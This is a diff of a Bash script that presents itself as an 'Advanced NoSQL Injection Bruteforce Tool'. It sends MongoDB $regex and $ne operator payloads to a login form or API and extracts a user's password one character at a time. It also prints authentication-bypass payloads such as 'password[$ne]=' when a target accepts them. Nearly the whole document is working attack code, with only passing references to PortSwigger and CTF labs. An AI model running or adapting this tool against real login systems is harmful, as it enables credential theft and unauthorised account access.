@@ -2,11 +2,10 @@
 
 # ╔══════════════════════════════════════════════════════════════╗
 # ║          Advanced NoSQL Injection Bruteforce Tool           ║
-# ║                    Version x003 (nosql)                     ║
+# ║                    Version 1.0  (nosql)                     ║
 # ║                    owner: x001                              ║
 # ╚══════════════════════════════════════════════════════════════╝
 
-# FIXED: Removed set -e to prevent sudden crashes on grep/curl failures
 set -o pipefail
 
 # ==================== CONFIGURATION ====================
@@ -19,20 +18,26 @@ VERBOSE=0
 COLORIZE=1
 USE_JSON=0
 USE_NESTED_OPS=0
+STRICT_MODE=0
 
 # Character sets
 CHARSET_LOWER="abcdefghijklmnopqrstuvwxyz"
 CHARSET_UPPER="ABCDEFGHIJKLMNOPQRSTUVWXYZ"
 CHARSET_DIGITS="0123456789"
 CHARSET_HEX="0123456789abcdef"
-DEFAULT_CHARSET="${CHARSET_LOWER}${CHARSET_UPPER}${CHARSET_DIGITS}"
+CHARSET_SPECIAL='-_{}!@#$%^&*()+=|\\:;\"'"'"'<>,.?/~`'
+CHARSET_ALNUM="${CHARSET_LOWER}${CHARSET_UPPER}${CHARSET_DIGITS}"
+CHARSET_ALNUM_SPECIAL="${CHARSET_ALNUM}-_{}"
+# All printable ASCII (32-126)
+CHARSET_ALL_ASCII=$(printf '%s' {32..126} | tr -d '\n')
+
+DEFAULT_CHARSET="${CHARSET_ALNUM_SPECIAL}"
 
 # ==================== COLORS ====================
 if [[ $COLORIZE -eq 1 ]]; then
     RED='\033[0;31m'; GREEN='\033[0;32m'; YELLOW='\033[1;33m'
     BLUE='\033[0;34m'; PURPLE='\033[0;35m'; CYAN='\033[0;36m'
-    WHITE='\033[1;37m'; NC='\033[0m'
-    BOLD='\033[1m'; DIM='\033[2m'
+    WHITE='\033[1;37m'; NC='\033[0m'; BOLD='\033[1m'; DIM='\033[2m'
 else
     RED=''; GREEN=''; YELLOW=''; BLUE=''; PURPLE=''; CYAN=''; WHITE=''; NC=''; BOLD=''; DIM=''
 fi
@@ -50,6 +55,16 @@ log() {
         DEBUG)   [[ $VERBOSE -eq 1 ]] && echo -e "${PURPLE}[DEBUG]${NC} ${timestamp} - ${message}" ;;
     esac
     echo "[${level}] ${timestamp} - ${message}" >> "$LOG_FILE" 2>/dev/null || true
+}
+
+# ═══════════════════════════════════════════════════════════════
+# NEW: Escape regex special characters properly
+# This replaces the broken \Q...\E approach
+# ═══════════════════════════════════════════════════════════════
+escape_regex() {
+    local str="$1"
+    # Escape all regex special characters: . * + ? [ ] ( ) { } | ^ $ \
+    echo "$str" | sed 's/[.[\*+?(){}|^$\\]/\\&/g'
 }
 
 fetch_csrf_token() {
@@ -97,7 +112,7 @@ show_banner() {
 ║      [ Information Sniffing Dog ]                            ║
 ║                                                              ║
 ║          Advanced NoSQL Injection Tool                       ║
-║                      x003                                    ║
+║                      x001                                    ║
 ║                   Tag: nosql                                 ║
 ╚══════════════════════════════════════════════════════════════╝
 EOF
@@ -115,32 +130,38 @@ ${WHITE}Required:${NC}
 ${WHITE}Optional:${NC}
   -p, --param PARAM       Parameter name for injection (default: password)
   -c, --charset CHARS     Custom character set to use
-  -C, --charset-type TYPE Charset type: alnum, ascii, hex (default: alnum)
+  -C, --charset-type TYPE Charset type:
+        alnum    - Letters + digits (default)
+        alnum+   - Letters + digits + -_{}
+        ascii    - All printable ASCII characters
+        hex      - Hexadecimal (0-9, a-f)
+        special  - Only special characters
   -m, --max-length NUM    Maximum password length (default: 50)
   -t, --timeout SEC       Request timeout in seconds (default: 10)
   -r, --retries NUM       Max retries per request (default: 3)
   -d, --delay SEC         Delay between requests (default: 0.1)
   -H, --header HEADER     Additional HTTP header (can be used multiple times)
   -M, --method METHOD     HTTP method: POST, GET (default: POST)
-  -f, --success-pattern   Success response pattern
+  -f, --success-pattern   Success response pattern (default: "logged":1)
   -o, --output FILE       Output file for results (default: results.txt)
   -J, --json              Force JSON content-type and payload format
   -N, --nested-ops        Use nested operators {"username":{"$eq":"..."}}
+  -E, --exact             Strict mode: only match exact pattern
   -v, --verbose           Enable verbose output
   -q, --quiet             Quiet mode (minimal output)
   --no-color              Disable colored output
   -h, --help              Show this help message
 
 ${WHITE}Examples:${NC}
-  $0 -u http://target.com/login -U admin
-  $0 -u http://target.com/api/login -U admin -J -f "token"
-  $0 -u http://target.com/login -U admin -C hex -m 32
+  $0 -u http://target.com/api/login -U admin -E
+  $0 -u http://target.com/api/login -U admin -C ascii -E
+  $0 -u http://target.com/api/login -U admin -c 'abc123{}_' -E
 EOF
     exit 0
 }
 
 check_dependencies() {
-    local deps=("curl" "grep" "date")
+    local deps=("curl" "grep" "date" "sed")
     for dep in "${deps[@]}"; do
         if ! command -v "$dep" &> /dev/null; then
             log ERROR "Required dependency '$dep' not found!"
@@ -157,6 +178,9 @@ validate_url() {
     fi
 }
 
+# ═══════════════════════════════════════════════════════════════
+# FIXED: make_request uses escape_regex() instead of \Q...\E
+# ═══════════════════════════════════════════════════════════════
 make_request() {
     local url="$1"; local username="$2"; local param="$3"
     local regex_pattern="$4"; local method="$5"; local cookie_header="$6"
@@ -173,7 +197,6 @@ make_request() {
         csrf_token=$(fetch_csrf_token "$url" "$cookie_val")
     fi
     
-    # Safe array-based curl command construction
     local -a curl_args=(-s -L --max-time "$TIMEOUT")
     
     if [[ -n "$cookie_val" ]]; then
@@ -185,19 +208,24 @@ make_request() {
         curl_args+=(-H "$header")
     done
     
+    # Escape regex special characters in the pattern
+    local escaped_pattern
+    escaped_pattern=$(escape_regex "$regex_pattern")
+    
     if [[ "$method" == "POST" ]]; then
         curl_args+=(-X POST)
         if [[ "$USE_JSON" -eq 1 ]]; then
             curl_args+=(-H "Content-Type: application/json")
             local json_payload
-            json_payload=$(build_json_payload "$username" "$param" "$regex_pattern")
+            json_payload=$(build_json_payload "$username" "$param" "$escaped_pattern")
             curl_args+=(-d "$json_payload")
         else
             curl_args+=(--data-urlencode "username=$username")
             if [[ -n "$csrf_token" ]]; then
                 curl_args+=(--data-urlencode "csrf=$csrf_token")
             fi
-            curl_args+=(--data-urlencode "${param}[\$regex]=^\\Q${regex_pattern}\\E")
+            # FIXED: Use escaped pattern directly, no \Q...\E
+            curl_args+=(--data-urlencode "${param}[\$regex]=^${escaped_pattern}")
         fi
     else
         curl_args+=(-G)
@@ -205,7 +233,7 @@ make_request() {
         if [[ -n "$csrf_token" ]]; then
             curl_args+=(--data-urlencode "csrf=$csrf_token")
         fi
-        curl_args+=(--data-urlencode "${param}[\$regex]=^\\Q${regex_pattern}\\E")
+        curl_args+=(--data-urlencode "${param}[\$regex]=^${escaped_pattern}")
     fi
     
     curl_args+=("$url")
@@ -213,7 +241,7 @@ make_request() {
     local attempt=0
     while [[ $attempt -lt $MAX_RETRIES ]]; do
         attempt=$((attempt + 1))
-        log DEBUG "Attempt $attempt/$MAX_RETRIES | Pattern: ^${regex_pattern}"
+        log DEBUG "Attempt $attempt/$MAX_RETRIES | Pattern: ^${escaped_pattern}"
         
         local response
         response=$(curl "${curl_args[@]}" 2>/dev/null) || {
@@ -226,27 +254,33 @@ make_request() {
         return 0
     done
     
-    log ERROR "All $MAX_RETRIES attempts failed for pattern: ^${regex_pattern}"
+    log ERROR "All $MAX_RETRIES attempts failed for pattern: ^${escaped_pattern}"
     return 1
 }
 
 check_success() {
     local response="$1"; local pattern="$2"
     
-    # Universal Check: PortSwigger/CTF success pages
-    if echo "$response" | grep -qiE "(My Account|Congratulations|Welcome back|logout|success|token)" 2>/dev/null; then
+    if [[ "$STRICT_MODE" -eq 1 ]]; then
+        if echo "$response" | grep -qF "$pattern" 2>/dev/null; then
+            return 0
+        fi
+        return 1
+    fi
+    
+    if echo "$response" | grep -qiE "\b(My Account|Congratulations|Welcome back)\b" 2>/dev/null; then
         return 0
     fi
 
     if [[ "$USE_JSON" -eq 1 ]]; then
-        if echo "$response" | grep -qE '"(token|user|authenticated)"' 2>/dev/null; then
+        if echo "$response" | grep -qE '"(token|user|authenticated)"\s*:' 2>/dev/null; then
             return 0
         fi
-        if [[ "$pattern" != '"logged":1' ]] && echo "$response" | grep -q "$pattern" 2>/dev/null; then
+        if [[ "$pattern" != '"logged":1' ]] && echo "$response" | grep -qF "$pattern" 2>/dev/null; then
             return 0
         fi
     else
-        if echo "$response" | grep -q "$pattern" 2>/dev/null; then
+        if echo "$response" | grep -qF "$pattern" 2>/dev/null; then
             return 0
         fi
     fi
@@ -259,7 +293,7 @@ pre_validate_target() {
     local method="$4"; local cookie_for_csrf="$5"; shift 5
     local extra_headers=("$@")
     
-    log INFO "Running smart pre-validation (Raw Length + Keyword Check)..."
+    log INFO "Running smart pre-validation..."
     
     local resp_valid resp_invalid
     resp_valid=$(make_request "$url" "$username" "$param" "a" "$method" "$cookie_for_csrf" "${extra_headers[@]+"${extra_headers[@]}"}") || true
@@ -272,36 +306,30 @@ pre_validate_target() {
     [[ $diff -lt 0 ]] && diff=$((-diff))
     
     local valid_has_success=0 invalid_has_success=0
-    echo "$resp_valid" | grep -qiE "(My Account|Congratulations|Welcome back|token|authenticated)" 2>/dev/null && valid_has_success=1
-    echo "$resp_invalid" | grep -qiE "(My Account|Congratulations|Welcome back|token|authenticated)" 2>/dev/null && invalid_has_success=1
+    check_success "$resp_valid" '"logged":1' && valid_has_success=1
+    check_success "$resp_invalid" '"logged":1' && invalid_has_success=1
     
     if [[ $diff -lt 100 && "$valid_has_success" -eq 1 && "$invalid_has_success" -eq 1 ]]; then
         log ERROR "PRE-VALIDATION FAILED: Responses are functionally IDENTICAL!"
-        log ERROR "Diagnosis: Authentication Bypass detected (NOT blind extraction)."
-        log ERROR "Both valid and invalid patterns return success pages."
+        log ERROR "Diagnosis: Authentication Bypass detected."
         log ERROR ""
         log ERROR "Recommended Manual Payloads:"
         if [[ "$USE_JSON" -eq 1 ]]; then
             log ERROR '  {"username":{"$eq":"'"$username"'"},"password":{"$ne":""}}'
-            log ERROR '  {"username":{"$regex":"^admin.*"},"password":{"$ne":""}}'
         else
             log ERROR '  username='"$username"'&password[$ne]='
-            log ERROR '  username='"$username"'&password[$regex]=^admin.*'
         fi
-        log ERROR ""
-        log ERROR "Action: Use these payloads directly in Burp Repeater to bypass login."
         return 1
     fi
     
-    log INFO "Pre-validation PASSED! Response differentiation confirmed."
+    log INFO "Pre-validation PASSED!"
     return 0
 }
 
-# NEW: Progress bar function for better UI
 show_progress() {
-    local current="$1"; local total="$2"; local width=40
-    local percentage=$((current * 100 / total))
-    local filled=$((current * width / total))
+    local current="$1"; local total="$2"; local width=30
+    local percentage=$((current * 100 / (total > 0 ? total : 1)))
+    local filled=$((current * width / (total > 0 ? total : 1)))
     local empty=$((width - filled))
     
     local bar=""
@@ -311,7 +339,6 @@ show_progress() {
     echo -ne "${DIM}[${bar}]${NC} ${GREEN}${percentage}%${NC}"
 }
 
-# NEW: Format seconds to human readable
 format_time() {
     local seconds="$1"
     if [[ $seconds -ge 3600 ]]; then
@@ -337,34 +364,34 @@ bruteforce_password() {
         fi
     done
     
-    if ! pre_validate_target "$url" "$username" "$param" "$method" "$cookie_for_csrf" "${extra_headers[@]+"${extra_headers[@]}"}"; then
-        {
-            echo "=========================================="
-            echo "⚠️  AUTHENTICATION BYPASS DETECTED        "
-            echo "=========================================="
-            echo "Type: NoSQL Operator Injection (Auth Bypass)"
-            echo "Username: $username                        "
-            echo "Password: NOT REQUIRED (Bypassed)          "
-            echo "Recommended Payload:                       "
-            if [[ "$USE_JSON" -eq 1 ]]; then
-                echo '  {"username":{"$eq":"'"$username"'"},"password":{"$ne":""}}'
-            else
-                echo '  username='"$username"'&password[$ne]='
-            fi
-            echo "=========================================="
-        } >> "$OUTPUT_FILE"
-        return 1
+    if [[ "$STRICT_MODE" -eq 0 ]]; then
+        if ! pre_validate_target "$url" "$username" "$param" "$method" "$cookie_for_csrf" "${extra_headers[@]+"${extra_headers[@]}"}"; then
+            {
+                echo "=========================================="
+                echo "⚠️  AUTHENTICATION BYPASS DETECTED        "
+                echo "=========================================="
+                echo "Recommended Payload:"
+                if [[ "$USE_JSON" -eq 1 ]]; then
+                    echo '  {"username":{"$eq":"'"$username"'"},"password":{"$ne":""}}'
+                else
+                    echo '  username='"$username"'&password[$ne]='
+                fi
+                echo "=========================================="
+            } >> "$OUTPUT_FILE"
+            return 1
+        fi
     fi
     
     local found=""; local position=0; local total_attempts=0
     local start_time=$(date +%s)
     local last_char_found=""; local consecutive_same_char=0
-    local charset_len=${#charset}
     
     log INFO "Starting character-by-character extraction..."
     log INFO "Target: $url | User: $username | Param: $param"
     log INFO "Mode: $([ "$USE_JSON" -eq 1 ] && echo 'JSON API' || echo 'HTML Form')"
-    log INFO "Charset: ${charset_len} characters | Max Length: $max_length"
+    log INFO "Charset: ${#charset} characters | Max Length: $max_length"
+    log INFO "Strict Mode: $([ "$STRICT_MODE" -eq 1 ] && echo 'ON' || echo 'OFF')"
+    log INFO "Success Pattern: ${BOLD}$success_pattern${NC}"
     echo ""
     
     while [[ ${#found} -lt $max_length ]]; do
@@ -372,17 +399,16 @@ bruteforce_password() {
         local hit=0
         local pos_start=$(date +%s)
         
-        echo -ne "${BLUE}[Position $position]${NC} Testing... "
+        echo -ne "${BLUE}[Position $position]${NC} Testing (${#charset} chars)... "
         
         for ((i=0; i<${#charset}; i++)); do
             local c="${charset:i:1}"
             local current_pattern="${found}${c}"
             total_attempts=$((total_attempts + 1))
             
-            # Show progress within charset
             if [[ $VERBOSE -eq 1 ]]; then
                 show_progress $i ${#charset}
-                echo -ne " | Char: '${c}'"
+                echo -ne " | '${c}'"
             fi
             
             local response
@@ -402,8 +428,7 @@ bruteforce_password() {
                     if [[ $consecutive_same_char -ge 3 ]]; then
                         echo ""
                         log ERROR "Detected 3+ consecutive identical characters ('$c')."
-                        log ERROR "This indicates an Auth Bypass that passed pre-validation."
-                        log ERROR "Stopping extraction to prevent infinite loop."
+                        log ERROR "Stopping to prevent infinite loop."
                         return 1
                     fi
                 else
@@ -411,7 +436,6 @@ bruteforce_password() {
                     last_char_found="$c"
                 fi
                 
-                # Calculate ETA
                 local pos_end=$(date +%s)
                 local pos_duration=$((pos_end - pos_start))
                 local elapsed=$((pos_end - start_time))
@@ -419,21 +443,21 @@ bruteforce_password() {
                 local remaining_chars=$((max_length - position))
                 local eta=$((avg_per_char * remaining_chars))
                 
-                echo -e "${GREEN}✓ Found: '${c}'${NC} | ${DIM}${pos_duration}s${NC} | ETA: ${CYAN}$(format_time $eta)${NC}"
-                echo -e "  Current: ${WHITE}${BOLD}${found}${NC}"
+                echo -e "${GREEN}✓ '${c}'${NC} | ${DIM}${pos_duration}s${NC} | ETA: ${CYAN}$(format_time $eta)${NC}"
+                echo -e "  ${WHITE}${BOLD}→ ${found}${NC}"
                 echo "$(date '+%Y-%m-%d %H:%M:%S') - Pos $position: '$c' -> '$found'" >> "$OUTPUT_FILE"
                 sleep "$DELAY"
                 break
             fi
             
-            if [[ $((i % 10)) -eq 0 && $i -gt 0 ]]; then
+            if [[ $VERBOSE -eq 0 && $((i % 10)) -eq 0 && $i -gt 0 ]]; then
                 echo -ne "."
             fi
         done
         
         if [[ $hit -eq 0 ]]; then
             echo ""
-            log SUCCESS "No more matching characters found at position $position"
+            log SUCCESS "No more matching characters at position $position"
             break
         fi
         echo ""
@@ -466,17 +490,17 @@ bruteforce_password() {
         echo "Total Attempts: $total_attempts"
         echo "Duration: ${duration}s"
         echo "Mode: $([ "$USE_JSON" -eq 1 ] && echo 'JSON API' || echo 'HTML Form')"
+        echo "Strict Mode: $([ "$STRICT_MODE" -eq 1 ] && echo 'ON' || echo 'OFF')"
         echo "=========================================="
     } >> "$OUTPUT_FILE"
     
     if [[ -z "$found" ]]; then
-        log WARN "No password/flag was found. The target may not be vulnerable."
+        log WARN "No password/flag was found."
         return 1
     fi
     return 0
 }
 
-# ==================== MAIN ====================
 main() {
     show_banner
     
@@ -493,10 +517,12 @@ main() {
             -c|--charset) charset="$2"; shift 2 ;;
             -C|--charset-type)
                 case "$2" in
-                    alnum) charset="$DEFAULT_CHARSET" ;;
-                    ascii) charset=$(printf '%s' {32..126} | tr -d '\n' | sed 's/./\\x&/g' | xargs printf) ;;
-                    hex) charset="$CHARSET_HEX" ;;
-                    *) log ERROR "Unknown charset type: $2"; exit 1 ;;
+                    alnum)    charset="$CHARSET_ALNUM" ;;
+                    alnum+)   charset="$CHARSET_ALNUM_SPECIAL" ;;
+                    ascii)    charset="$CHARSET_ALL_ASCII" ;;
+                    hex)      charset="$CHARSET_HEX" ;;
+                    special)  charset="$CHARSET_SPECIAL" ;;
+                    *)        log ERROR "Unknown charset type: $2"; exit 1 ;;
                 esac; shift 2 ;;
             -m|--max-length) max_length="$2"; shift 2 ;;
             -t|--timeout) TIMEOUT="$2"; shift 2 ;;
@@ -508,6 +534,7 @@ main() {
             -o|--output) OUTPUT_FILE="$2"; shift 2 ;;
             -J|--json) USE_JSON=1; shift ;;
             -N|--nested-ops) USE_NESTED_OPS=1; shift ;;
+            -E|--exact) STRICT_MODE=1; shift ;;
             -v|--verbose) VERBOSE=1; shift ;;
             -q|--quiet|--no-color) COLORIZE=0; shift ;;
             -h|--help) usage ;;
@@ -524,7 +551,7 @@ main() {
     check_dependencies
     
     echo "NoSQL Injection Bruteforce Log - $(date)" > "$LOG_FILE"
-    echo "Tool Version: x003 | Tag: nosql" >> "$LOG_FILE"
+    echo "Tool Version: x004 | Tag: nosql" >> "$LOG_FILE"
     echo "==========================================" >> "$LOG_FILE"
     
     log INFO "Configuration loaded successfully"
